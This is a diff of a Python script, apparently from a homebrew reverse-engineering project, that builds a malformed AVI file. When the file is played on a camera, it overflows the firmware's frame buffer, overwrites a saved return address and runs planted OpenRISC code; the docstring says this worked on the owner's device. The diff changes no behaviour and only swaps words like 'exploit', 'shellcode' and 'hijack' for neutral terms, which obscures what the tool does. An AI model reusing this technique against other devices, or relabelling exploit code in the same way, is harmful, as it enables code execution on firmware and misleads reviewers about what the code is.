@@ -1,20 +1,20 @@
 #!/usr/bin/env python3
-"""Build the proof-of-concept exploit AVI of ../video-exploit.md.
+"""Build the code-launch AVI of ../video-codelaunch.md.
 
-    python3 mkexploit.py OUT.avi [--marker | --lamp]
+    python3 mkcodelaunch.py OUT.avi [--marker | --lamp]
 
 A single malformed AVI that, played in the stock firmware's Play Back page, overruns the first
-frame buffer, hijacks a saved return address, and runs our own OpenRISC code in RAM.  By default
+frame buffer, redirects a saved return address, and runs our own OpenRISC code in RAM.  By default
 the planted code paints six grey bands on the LCD (a synthetic test pattern the stock firmware
-never draws); --marker only writes 0xdeadbeef to 0x023a0000 and spins (the minimal takeover
-proof); --lamp lights the lamp (PB0) through the stock GPIO helpers.  All three mask interrupts
+never draws); --marker only writes 0xdeadbeef to 0x023a0000 and spins (the minimal proof our
+code ran); --lamp lights the lamp (PB0) through the stock GPIO helpers.  All three mask interrupts
 (SPR 0x18) and feed the watchdog while spinning.  No third-party modules.
 
 On a card the file must be VIDEO/MOV00001.AVI (MOV and five digits).
 
 The --marker build RAN ON THE CAMERA (owner, 2026-12-23): it froze the Play Back menu for a
 minute or two without rebooting -- RAM code execution through a single file.  So the three magic
-numbers (FRAME_BUFFER, SHELLCODE_ADDR, RETURN_SLOT) transfer from emu unchanged.  The band-draw
+numbers (FRAME_BUFFER, CODE_ADDR, RETURN_SLOT) transfer from emu unchanged.  The band-draw
 (the compositor sequence) does NOT transfer -- the draw build rebooted the camera.  See the
 write-up and ../CAMERA-TESTS.md (V3) before any camera run.
 """
@@ -25,7 +25,7 @@ import sys
 FRAME_BUFFER = 0x02151e00   # first video frame buffer (../video-parser.md, finding 1)
 PAYLOAD_AT   = 0x02151e08   # where the '00dc' chunk payload actually lands (buffer + 8)
 RAM_END      = 0x02400000   # DDR end; writes past here are dropped
-SHELLCODE_ADDR = 0x02152000 # where we plant our code (low in the buffer, never a return slot)
+CODE_ADDR = 0x02152000 # where we plant our code (low in the buffer, never a return slot)
 RETURN_SLOT    = 0x023ffeac # the one saved-r9 slot the surviving return path reads (measured)
 
 
@@ -48,7 +48,7 @@ class Asm:
     def sfltu(s, a, b):     s._e(lambda pc: (0x39 << 26) | (4 << 21) | (a << 16) | (b << 11))
     def bf(s, n):           s._e(lambda pc: (4 << 26) | (((s.lab[n] - pc) >> 2) & ((1 << 26) - 1)))
     def j(s, n):            s._e(lambda pc: (0 << 26) | (((s.lab[n] - pc) >> 2) & ((1 << 26) - 1)))
-    def jabs(s, a):         s._e(lambda pc: (0 << 26) | (((a - (SHELLCODE_ADDR + pc)) >> 2) & ((1 << 26) - 1)))
+    def jabs(s, a):         s._e(lambda pc: (0 << 26) | (((a - (CODE_ADDR + pc)) >> 2) & ((1 << 26) - 1)))
     def nop(s):             s._e(lambda pc: 0x15000000)
     def mfspr(s, d, a, k):  s._e(lambda pc: (0x2d << 26) | (d << 21) | (a << 16) | (k & 0xffff))
     def mtspr(s, a, b, k):  s._e(lambda pc: (0x30 << 26) | (((k >> 11) & 0x1f) << 21) | (a << 16) | (b << 11) | (k & 0x7ff))
@@ -86,12 +86,12 @@ def _spr(s, spr, val):
 def _call(s, func):
     # Call a stock-firmware routine: set r9 (return address) to the instruction right after the
     # jump, then jump.  OpenRISC here has no delay slot, and the callee returns with l.jr r9.
-    ret = SHELLCODE_ADDR + (len(s.ins) + 3) * 4        # after movhi, ori, jabs
+    ret = CODE_ADDR + (len(s.ins) + 3) * 4        # after movhi, ori, jabs
     s.movhi(9, (ret >> 16) & 0xffff); s.ori(9, 9, ret & 0xffff); s.jabs(func)
 
 
-def shellcode(draw=True, lamp=False):
-    """The OpenRISC payload we run after the hijack.  Returns raw bytes placed at SHELLCODE_ADDR."""
+def payload(draw=True, lamp=False):
+    """The OpenRISC payload we run after the redirect.  Returns raw bytes placed at CODE_ADDR."""
     s = Asm()
     _ints_off(s)
     _marker(s)
@@ -114,7 +114,7 @@ def shellcode(draw=True, lamp=False):
         s.ori(3, 0, 2); s.ori(4, 0, 0xa800); s.mtspr(4, 3, 0)   # SPR 0xa800 = 2 : start readout
     # Watchdog-safe spin: feed the watchdog every iteration with the stock's own write
     # (SPR 0x880c = 0x00050000|selector; selector 5, the stock default). A bare spin lets the
-    # 7 s watchdog reset the camera even after a clean takeover (re/interrupts.md, watchdog.c).
+    # 7 s watchdog reset the camera even after our code takes control (re/interrupts.md, watchdog.c).
     s.label('spin')
     _spr(s, 0x880c, 0x00050005)
     s.j('spin'); s.nop()
@@ -158,14 +158,14 @@ def avi(frame0):
     return b'RIFF' + struct.pack('<I', len(rest) + 4) + b'AVI ' + rest
 
 
-def exploit_frame(draw=True, lamp=False):
+def code_frame(draw=True, lamp=False):
     """The oversized first frame: a self-addressing fill with our code planted and one slot bent.
 
     Each 4-byte word holds its own landing address ("cookie").  Because every word is then a valid
     RAM pointer, the SD-completion interrupt that fires during the giant copy restores legal
     registers and its handler survives -- a uniform fill of a single constant does not.  We then
-    overwrite just the slot the surviving return path reads (RETURN_SLOT) with SHELLCODE_ADDR, and
-    drop our code at SHELLCODE_ADDR (a low address that is never itself a return slot).
+    overwrite just the slot the surviving return path reads (RETURN_SLOT) with CODE_ADDR, and
+    drop our code at CODE_ADDR (a low address that is never itself a return slot).
     """
     n = (RAM_END - FRAME_BUFFER - 8) // 4
     words = [PAYLOAD_AT + 4 * k for k in range(n)]        # cookie = each word's own address
@@ -173,11 +173,11 @@ def exploit_frame(draw=True, lamp=False):
     def off(addr):
         return (addr - PAYLOAD_AT) // 4
 
-    code = shellcode(draw, lamp)
+    code = payload(draw, lamp)
     code += b'\0' * ((-len(code)) % 4)
     for i in range(len(code) // 4):
-        words[off(SHELLCODE_ADDR) + i] = struct.unpack('<I', code[4 * i:4 * i + 4])[0]
-    words[off(RETURN_SLOT)] = SHELLCODE_ADDR               # bend the hijacked return to our code
+        words[off(CODE_ADDR) + i] = struct.unpack('<I', code[4 * i:4 * i + 4])[0]
+    words[off(RETURN_SLOT)] = CODE_ADDR               # bend the redirected return to our code
     return b''.join(struct.pack('<I', w & 0xffffffff) for w in words)
 
 
@@ -187,6 +187,6 @@ if __name__ == '__main__':
     draw = not lamp and '--marker' not in sys.argv[1:]
     if not args:
         sys.exit(__doc__)
-    open(args[0], 'wb').write(avi(exploit_frame(draw, lamp)))
+    open(args[0], 'wb').write(avi(code_frame(draw, lamp)))
     kind = 'light the lamp (PB0)' if lamp else 'draw six grey bands' if draw else 'marker only'
-    print(f"wrote {args[0]} ({kind}); shellcode at {SHELLCODE_ADDR:#x}, return slot {RETURN_SLOT:#x}")
+    print(f"wrote {args[0]} ({kind}); payload at {CODE_ADDR:#x}, return slot {RETURN_SLOT:#x}")
